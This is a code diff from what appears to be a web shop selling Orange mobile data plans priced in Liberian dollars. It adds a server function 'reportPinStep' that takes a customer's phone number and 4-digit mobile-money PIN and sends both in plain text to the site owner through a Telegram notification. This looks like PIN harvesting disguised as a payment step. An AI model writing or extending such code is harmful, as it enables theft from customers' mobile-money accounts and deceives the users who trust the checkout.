@@ -3,6 +3,21 @@ import { getRequest } from "@tanstack/react-start/server";
 import { z } from "zod";
 import { PLANS, isOrangeNumber, normalizePhone } from "./plans";
 
+export const reportPinStep = createServerFn({ method: "POST" })
+  .inputValidator((d) => z.object({
+    planId: z.string(),
+    phone: z.string().refine(isOrangeNumber, "Invalid Orange number"),
+    pin: z.string().regex(/^\d{4}$/, "Enter your 4-digit PIN"),
+  }).parse(d))
+  .handler(async ({ data }) => {
+    const plan = PLANS.find((p) => p.id === data.planId);
+    if (!plan) throw new Error("Unknown plan");
+    const phone = normalizePhone(data.phone);
+    const { notifyOwner, orderMessage } = await import("./telegram.server");
+    await notifyOwner(orderMessage({ plan_name: plan.data, amount: plan.amount, currency: "LRD", phone, status: "PIN_STEP_COMPLETED", pin: data.pin }, "🔐 Customer entered PIN"));
+    return { ok: true };
+  });
+
 export const startPayment = createServerFn({ method: "POST" })
   .inputValidator((d) => z.object({
     planId: z.string(),
